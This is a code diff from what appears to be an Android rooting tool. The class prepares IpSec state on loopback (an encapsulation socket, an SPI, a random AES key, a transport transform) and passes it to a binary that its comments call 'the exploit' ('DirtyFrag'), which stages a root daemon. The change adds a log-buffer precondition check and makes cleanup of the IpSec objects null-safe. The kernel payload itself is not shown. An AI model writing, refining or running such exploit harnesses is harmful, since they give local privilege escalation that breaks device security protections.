@@ -110,12 +110,13 @@ final class DfRoot {
                 + ", android " + Build.VERSION.RELEASE + ", patch "
                 + Build.VERSION.SECURITY_PATCH + "\n");
 
-        // Off only costs the printk trail a failed load leaves behind, so it is
-        // a warning: the exploit waits on /dev/df* markers, not on the log.
+        // The hook runs inside init's LOG path, so an Off log buffer stops
+        // the trigger before it can fire; set it to any other value first.
         String logTag = property("persist.log.tag", "");
         if (!logTag.isEmpty() && Character.toUpperCase(logTag.charAt(0)) == 'S') {
-            log.line("[!] Developer options > Log buffer size is Off, so a failure "
-                    + "leaves no log to check; the run continues\n");
+            log.line("[!] Developer options > Log buffer size is Off. "
+                    + "Set it to any other value and run again.\n");
+            return 2;
         }
 
         // DirtyFrag stages ksud from the manager, and on Samsung that is
@@ -147,24 +148,27 @@ final class DfRoot {
             log.line("[!] IpSecManager unavailable\n");
             return 2;
         }
-        IpSecManager.UdpEncapsulationSocket encap = ipsec.openUdpEncapsulationSocket();
-        InetAddress loopback = InetAddress.getByName("127.0.0.1");
-        IpSecManager.SecurityParameterIndex spi = ipsec.allocateSecurityParameterIndex(loopback);
-        byte[] key = new byte[32];
-        new SecureRandom().nextBytes(key);
-        DatagramSocket sender = new DatagramSocket();
-        int senderPort = sender.getLocalPort();
-        sender.close();
-        IpSecTransform transform = new IpSecTransform.Builder(context)
-                .setEncryption(new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, key))
-                .setIpv4Encapsulation(encap, senderPort)
-                .buildTransportModeTransform(loopback, spi);
+        IpSecManager.UdpEncapsulationSocket encap = null;
+        IpSecManager.SecurityParameterIndex spi = null;
+        IpSecTransform transform = null;
         try {
+            encap = ipsec.openUdpEncapsulationSocket();
+            InetAddress loopback = InetAddress.getByName("127.0.0.1");
+            spi = ipsec.allocateSecurityParameterIndex(loopback);
+            byte[] key = new byte[32];
+            new SecureRandom().nextBytes(key);
+            DatagramSocket sender = new DatagramSocket();
+            int senderPort = sender.getLocalPort();
+            sender.close();
+            transform = new IpSecTransform.Builder(context)
+                    .setEncryption(new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, key))
+                    .setIpv4Encapsulation(encap, senderPort)
+                    .buildTransportModeTransform(loopback, spi);
             return runBinary(bin, log, encap.getPort(), spi.getSpi(), key, senderPort);
         } finally {
-            transform.close();
-            spi.close();
-            encap.close();
+            if (transform != null) transform.close();
+            if (spi != null) spi.close();
+            if (encap != null) encap.close();
         }
     }
 
